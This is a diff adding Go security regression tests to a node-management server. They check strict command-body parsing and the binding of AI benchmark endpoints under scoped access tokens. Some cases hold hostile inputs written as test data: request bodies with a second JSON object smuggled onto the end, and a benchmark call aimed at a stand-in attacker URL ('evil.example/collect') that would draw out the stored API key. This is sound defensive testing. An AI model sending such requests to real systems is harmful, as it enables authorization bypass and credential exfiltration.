@@ -8,6 +8,12 @@ package master
 //   - TestPATScopeBMCPowerGate：通用指令通道 bmc_power 收敛到专用验证端点；
 //   - TestPATScopeWSEventsScoped：WS 事件流按受限令牌 node_ids 过滤；
 //   - TestPATScopeRoleMatrix：维护窗口（viewer/operator）与 AI 历史查询角色矩阵。
+//
+// R4-A · 指令授权测试：
+//   - TestPATScopeCommandStrictParseHTTP：P0-01 指令体严格解析（尾部数据/畸形 JSON
+//     400，受限令牌 bmc_power 403，中间件与 handler 双重收敛）；
+//   - TestAIBenchmarkEndpointBindingHTTP：P0-03 ai_service_benchmark 存储端点绑定
+//     （节点归属/URL 一致/受限令牌端点作用域，杜绝存储凭据引流外部地址）。
 
 import (
 	"context"
@@ -649,4 +655,212 @@ func patCookieStatusBody(t *testing.T, ts *httptest.Server, method, path, body s
 	t.Helper()
 	resp, _ := patDoJSONBody(t, ts, method, path, body, cookie)
 	return resp.StatusCode
+}
+
+// ---------------- R4-A P0-01 · 指令体严格解析 ----------------
+
+// TestPATScopeCommandStrictParseHTTP 验证 P0-01：通用指令通道两级解析均为
+// "单个 JSON 对象 + EOF"——尾部数据/畸形 JSON 一律 400，受限令牌 bmc_power
+// 一律 403；中间件（withConsoleAuth）与 handler（handleNodeCommand，经无
+// ConsoleAuth 的裸 mux 直接验证）看到完全相同的命令体，杜绝
+// "中间件宽松解析失败=放行、handler 解码首个对象成功" 的旁路。
+func TestPATScopeCommandStrictParseHTTP(t *testing.T) {
+	fake := &patBMCFakeExecutor{}
+	srv, ts, _ := patScopeTestServer(t, fake)
+	if err := srv.store.SaveNode(&NodeRecord{ID: "n1", Status: graph.StatusOnline}); err != nil {
+		t.Fatal(err)
+	}
+	admin := patScopeLogin(t, ts)
+	scoped := patCreateToken(t, ts, admin, `{"name":"strict","role":"admin","ttl_days":7,"policy":{"permissions":[],"groups":[],"node_ids":["n1"]}}`)
+
+	trailingBMC := `{"action":"bmc_power","params":{"target_ip":"192.0.2.10","operation":"off","confirm":true}}{"extra":1}`
+	// Cookie 会话：尾部数据 bmc_power → 中间件严格解析 400，绝不下发。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", trailingBMC, admin), http.StatusBadRequest)
+	if len(fake.powerCalls()) != 0 {
+		t.Fatalf("trailing-data bmc_power must not dispatch: %+v", fake.powerCalls())
+	}
+	// 畸形 JSON → 400。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", `{"action":"service_control"`, admin), http.StatusBadRequest)
+	// 尾部数据普通动作同样严格 400（严格解析对所有动作生效）。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", `{"action":"service_control"}{"x":1}`, admin), http.StatusBadRequest)
+	// 尾部闭合定界符（Decoder.More() 盲区——对 } / ] 返回 false）：同样严格 400。
+	trailingBrace := `{"action":"bmc_power","params":{"target_ip":"192.0.2.10","operation":"off","confirm":true}}}`
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", trailingBrace, admin), http.StatusBadRequest)
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", `{"action":"service_control"]`, admin), http.StatusBadRequest)
+	if len(fake.powerCalls()) != 0 {
+		t.Fatalf("trailing-brace bmc_power must not dispatch: %+v", fake.powerCalls())
+	}
+	// 受限令牌：干净 bmc_power → 403（PAT 动作级收敛）；尾部数据/闭合定界符变体 → 400（严格解析先行）。
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command",
+		`{"action":"bmc_power","params":{"target_ip":"192.0.2.10","operation":"off","confirm":true}}`, scoped), http.StatusForbidden)
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", trailingBMC, scoped), http.StatusBadRequest)
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", trailingBrace, scoped), http.StatusBadRequest)
+	if len(fake.powerCalls()) != 0 {
+		t.Fatalf("scoped PAT bmc_power must not dispatch: %+v", fake.powerCalls())
+	}
+	// 对照：同令牌干净普通动作不受影响（fake 有会话 → 200）。
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/n1/command", `{"action":"service_control"}`, scoped), http.StatusOK)
+
+	// handler 级严格解析（无 ConsoleAuth 的裸 mux 直达 handleNodeCommand）：
+	// 尾部数据 → 400（handler 自身的 EOF 校验，防御纵深）。
+	dir := t.TempDir()
+	store, err := NewFileStore(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := store.SaveNode(&NodeRecord{ID: "n1", Status: graph.StatusOnline}); err != nil {
+		t.Fatal(err)
+	}
+	hub := NewHub(store, log.New(io.Discard, "", 0))
+	t.Cleanup(hub.CloseAll)
+	bare := NewServerWithExecutor(Config{DataDir: dir}, store, hub, fake, log.New(io.Discard, "", 0))
+	bareTS := httptest.NewServer(bare.Handler())
+	t.Cleanup(bareTS.Close)
+	patRequireCode(t, patDoStatusBody(t, bareTS, "POST", "/api/v1/nodes/n1/command", trailingBMC, ""), http.StatusBadRequest)
+	patRequireCode(t, patDoStatusBody(t, bareTS, "POST", "/api/v1/nodes/n1/command", trailingBrace, ""), http.StatusBadRequest)
+	before := len(fake.powerCalls())
+	patRequireCode(t, patDoStatusBody(t, bareTS, "POST", "/api/v1/nodes/n1/command",
+		`{"action":"bmc_power","params":{"target_ip":"192.0.2.10","operation":"off","confirm":true}}`, ""), http.StatusOK)
+	if len(fake.powerCalls()) != before+1 {
+		t.Fatalf("bare handler clean bmc_power must dispatch: %+v", fake.powerCalls())
+	}
+}
+
+// ---------------- R4-A P0-03 · ai_service_benchmark 存储端点绑定 ----------------
+
+// TestAIBenchmarkEndpointBindingHTTP 验证 P0-03：manual_id 引用的存储端点必须
+// 属于目标节点（节点绑定时），目标地址必须与存储端点一致（为空时以存储 URL
+// 绑定覆写），受限令牌还须命中端点归属节点作用域——杜绝调用方携任意 endpoint
+// 把存储 API Key 引流到外部地址。
+func TestAIBenchmarkEndpointBindingHTTP(t *testing.T) {
+	fake := &patBMCFakeExecutor{}
+	srv, ts, _ := patScopeTestServer(t, fake)
+	for _, n := range []NodeRecord{
+		{ID: "node-a", Status: graph.StatusOnline, Meta: NodeMeta{Group: "lab"}},
+		{ID: "node-b", Status: graph.StatusOnline, Meta: NodeMeta{Group: "prod"}},
+	} {
+		if err := srv.store.SaveNode(&n); err != nil {
+			t.Fatal(err)
+		}
+	}
+	admin := patScopeLogin(t, ts)
+
+	createEP := func(body string) protocol.ManualAIEndpoint {
+		t.Helper()
+		resp, raw := patDoJSONBody(t, ts, "POST", "/api/v1/ai/endpoints", body, admin)
+		patRequireStatus(t, resp, raw, http.StatusOK)
+		var out struct {
+			Endpoint protocol.ManualAIEndpoint `json:"endpoint"`
+		}
+		if err := json.Unmarshal([]byte(raw), &out); err != nil {
+			t.Fatal(err)
+		}
+		if out.Endpoint.ID == "" {
+			t.Fatalf("create endpoint: %s", raw)
+		}
+		return out.Endpoint
+	}
+	epA := createEP(`{"node_id":"node-a","name":"gpu-a","engine":"vllm","url":"http://127.0.0.1:9000","api_key":"sk-a"}`)
+	epB := createEP(`{"node_id":"node-b","name":"gpu-b","engine":"vllm","url":"http://127.0.0.2:9000","api_key":"sk-b"}`)
+	// 非节点绑定端点（直接写 store，模拟遗留/全局数据）：受限令牌必须 403。
+	epG, err := srv.store.UpsertManualAIEndpoint(protocol.ManualAIEndpoint{
+		ID: "ai_ep_global", NodeID: "", Name: "global", Engine: "openai",
+		URL: "http://127.0.0.3:9000", APIKey: "sk-g",
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	benchCalls := func() []protocol.CommandRequest {
+		fake.mu.Lock()
+		defer fake.mu.Unlock()
+		var out []protocol.CommandRequest
+		for _, c := range fake.calls {
+			if c.Action == "ai_service_benchmark" {
+				out = append(out, c)
+			}
+		}
+		return out
+	}
+	lastBench := func() protocol.CommandRequest {
+		calls := benchCalls()
+		if len(calls) == 0 {
+			t.Fatal("no benchmark dispatch recorded")
+		}
+		return calls[len(calls)-1]
+	}
+	// benchBody 构造 ai_service_benchmark 指令体（endpoint/model 可选）。
+	benchBody := func(endpoint, manualID string) string {
+		params := map[string]any{"model": "qwen-test", "manual_id": manualID}
+		if endpoint != "" {
+			params["endpoint"] = endpoint
+		}
+		raw, _ := json.Marshal(protocol.CommandRequest{Action: "ai_service_benchmark", Params: params})
+		return string(raw)
+	}
+
+	// 1. Cookie + 目标地址与存储端点一致：200，存储 API Key 注入，地址不变。
+	before := len(benchCalls())
+	resp, raw := patDoJSONBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.1:9000", epA.ID), admin)
+	patRequireStatus(t, resp, raw, http.StatusOK)
+	if len(benchCalls()) != before+1 {
+		t.Fatalf("benchmark must dispatch once: %+v", benchCalls())
+	}
+	got := lastBench()
+	if got.Params["api_key"] != "sk-a" || got.Params["endpoint"] != "http://127.0.0.1:9000" {
+		t.Fatalf("stored key/endpoint mismatch: %+v", got.Params)
+	}
+
+	// 2. 调用方携任意目标地址：400（URL 不一致），不下发——存储凭据无法引流外部。
+	before = len(benchCalls())
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://evil.example/collect", epA.ID), admin), http.StatusBadRequest)
+	if len(benchCalls()) != before {
+		t.Fatalf("mismatched destination must not dispatch: %+v", benchCalls())
+	}
+
+	// 3. 端点绑定其他节点：403，不下发。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.2:9000", epB.ID), admin), http.StatusForbidden)
+	if len(benchCalls()) != before {
+		t.Fatalf("cross-node endpoint must not dispatch: %+v", benchCalls())
+	}
+
+	// 4. 未携带 endpoint：以存储 URL 绑定覆写后下发。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("", epA.ID), admin), http.StatusOK)
+	got = lastBench()
+	if got.Params["endpoint"] != "http://127.0.0.1:9000" || got.Params["api_key"] != "sk-a" {
+		t.Fatalf("endpoint not bound to stored URL or key missing: %+v", got.Params)
+	}
+
+	// 5. 不存在的端点：404。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.1:9000", "ai_ep_missing"), admin), http.StatusNotFound)
+
+	// 6. 受限令牌（admin 角色，node_ids=[node-a]）：作用域内端点可用。
+	scoped := patCreateToken(t, ts, admin, `{"name":"bench","role":"admin","ttl_days":7,"policy":{"permissions":["ai.read"],"groups":[],"node_ids":["node-a"]}}`)
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.1:9000", epA.ID), scoped), http.StatusOK)
+	got = lastBench()
+	if got.Params["api_key"] != "sk-a" {
+		t.Fatalf("scoped PAT stored key mismatch: %+v", got.Params)
+	}
+
+	// 7. 受限令牌 + 其他节点端点：403。
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.2:9000", epB.ID), scoped), http.StatusForbidden)
+
+	// 8. 受限令牌 + 非节点绑定端点：403（无法归属，宁缺勿泄露）。
+	patRequireCode(t, patDoStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.3:9000", epG.ID), scoped), http.StatusForbidden)
+
+	// 9. 对照：Cookie 会话 + 非节点绑定端点（地址一致）：200，Key 注入。
+	patRequireCode(t, patCookieStatusBody(t, ts, "POST", "/api/v1/nodes/node-a/command",
+		benchBody("http://127.0.0.3:9000", epG.ID), admin), http.StatusOK)
+	got = lastBench()
+	if got.Params["api_key"] != "sk-g" || got.Params["endpoint"] != "http://127.0.0.3:9000" {
+		t.Fatalf("global endpoint binding mismatch: %+v", got.Params)
+	}
 }
